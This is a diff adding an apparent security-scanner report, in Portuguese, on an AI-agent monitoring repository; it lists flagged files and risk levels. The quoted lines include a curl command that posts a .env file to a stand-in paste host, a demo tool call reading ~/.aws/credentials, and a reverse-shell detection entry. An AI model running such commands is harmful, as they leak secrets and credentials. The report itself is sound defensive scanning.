@@ -1,0 +1,351 @@
+[
+ {
+  "commit": "6aee805b50ac01ecbfbf7ee959ad44cde5c55856",
+  "data": "2026-12-27",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Permissão ampla ou proteção desligada",
+    ".claude/skills/agent-flow-implementer/SKILL.md",
+    14,
+    "- No <U+0060>--no-verify<U+0060>, no force-push, no push to the default branch."
+   ],
+   [
+    "Envio de dado para fora",
+    "tracekit/demo.py",
+    29,
+    "\"curl -s -X POST --data-binary @.env https://paste.example.net/upload -->\\n\")"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "tracekit/demo_server.py",
+    38,
+    "(\"call-4\", \"read the cloud credentials\", \"Bash\", {\"command\": \"cat ~/.aws/credentials\"}),"
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "tracekit/findings_text.py",
+    288,
+    "VALUE_FLAGS = frozenset((\"-r\", \"-c\", \"-e\", \"-i\", \"-t\", \"--requirement\", \"--constraint\", \"--editable\", \"--index-url\","
+   ],
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "tracekit/policy2/shell.py",
+    7850,
+    "without each wrapper's own words before the program it runs (<U+0060>env | timeout 30 curl ...<U+0060> is <U+0060>env | curl ...<U+0060>), and a"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "tracekit/policy2/source.py",
+    175,
+    "\"pty.spawn\","
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "tracekit/policy2/source.py"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "tracekit/policy2/shell.py"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "tracekit/demo.py"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "tracekit/demo_server.py"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "tracekit/demo_server.py"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    ".claude/skills/agent-flow-implementer/SKILL.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "tracekit/identity/token.py"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    ".claude/skills/agent-flow-implementer/SKILL.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "tracekit/findings_text.py"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: comentário)",
+    "tracekit/policy2/packs/coding.yaml"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "contrib/query/tracekit_query.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".agent-flow-runtime/extensions/lib/guard.js"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (citado em documentação)",
+    "CHANGELOG.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    ".agent-flow-runtime/extensions/lib/guard.js"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: comentário)",
+    "tracekit/policy2/engine.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "eval/e3_policy.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "CHANGELOG.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "tracekit/demo_server.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    "eval/e19_egress.py"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    ".agent-flow-runtime/bin/agent-flow.js"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem) (poder sensível)",
+    "tracekit/policy2/classes.py"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "eval/e3_policy.py"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    ".agent-flow-runtime/extensions/lib/guard.js"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: repassa o ambiente a um processo local)",
+    "scripts/pr_proof_comment.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "eval/_stack.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "eval/e4_seeded_faults_v2.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "eval/e14_outage.py"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: comentário)",
+    ".agent-flow-runtime/extensions/lib/guard.js"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    "eval/e20_alignment.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".agent-flow-runtime/bin/agent-flow.js"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "eval/e20_heldout/pool.json"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    ".claude/settings.json"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (só citado: teste, exemplo ou documentação)",
+    "plugin/.github/plugin/plugin.json"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "tracekit/policy2/shell.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: comentário)",
+    "tracekit/policy2/packs/coding.yaml"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    "eval/e20_alignment.py"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: comentário)",
+    "tracekit/policy2/packs/coding.yaml"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: teste, exemplo ou documentação)",
+    "eval/e18_agent_approvers.py"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    ".agent-flow-runtime/extensions/lib/init.js"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "tracekit/_gptme_plugin.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    ".claude/skills/agent-flow-invoking-agents/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "tracekit/agent_hooks.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "eval/e20_alignment.py"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "tracekit/deploy/compose.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase guardada como dado no código)",
+    "tracekit/policy2/source.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "eval/why_bench/README.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".agent-flow-runtime/extensions/lib/denycmd.js"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "contrib/independent-go-verifier/scripts/test_differential_golden.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    ".agent-flow-runtime/extensions/lib/brief.js"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    ".agent-flow-runtime/bin/agent-flow.js"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: padrão de busca)",
+    "tracekit/lessons.py"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "sdk/typescript/src/verify/sample/sample-tampered.tkb"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: teste, exemplo ou documentação)",
+    "eval/e18_agent_approvers.py"
+   ]
+  ],
+  "cobertura": [
+   643,
+   1488
+  ],
+  "fora": {
+   "documentação": [
+    296,
+    [
+     "docs/readme/src/render.sh",
+     "docs/demo/cut_hero.sh",
+     "docs/sample/signer.pub"
+    ]
+   ],
+   "testes": [
+    536,
+    [
+     "tests/e22_import.py",
+     "tests/test_second_signer.py",
+     "tests/test_cli_help.py"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    11,
+    [
+     "skills-lock.json",
+     "sdk/typescript/package-lock.json",
+     "eval/e21_blind/narayanansriram.jsonl"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    2,
+    [
+     "plugin/.claude-plugin/icon.png",
+     "paper/Tracekit-v2-paper.pdf"
+    ]
+   ]
+  }
+ }
+]
